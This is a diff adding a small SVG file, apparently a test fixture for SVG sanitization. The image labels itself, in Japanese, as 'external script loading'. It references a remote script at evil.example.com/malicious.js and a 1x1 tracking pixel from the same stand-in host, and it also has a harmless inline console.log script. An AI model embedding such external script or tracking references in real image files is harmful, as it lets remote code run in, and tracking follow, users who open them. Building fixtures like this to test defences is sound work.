@@ -1,0 +1,16 @@
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="200" height="200">
+  <rect width="200" height="200" fill="#9C27B0"/>
+  <text x="100" y="100" text-anchor="middle" fill="white" font-size="16">外部スクリプト読み込み</text>
+
+  <!-- 外部スクリプトの参照（実際には存在しないURL） -->
+  <script type="text/javascript" xlink:href="https://evil.example.com/malicious.js"/>
+
+  <!-- 外部画像の参照 -->
+  <image xlink:href="https://evil.example.com/tracking-pixel.png" width="1" height="1"/>
+
+  <script type="text/javascript">
+    <![CDATA[
+    console.log('外部リソースを読み込もうとしています');
+    ]]>
+  </script>
+</svg>
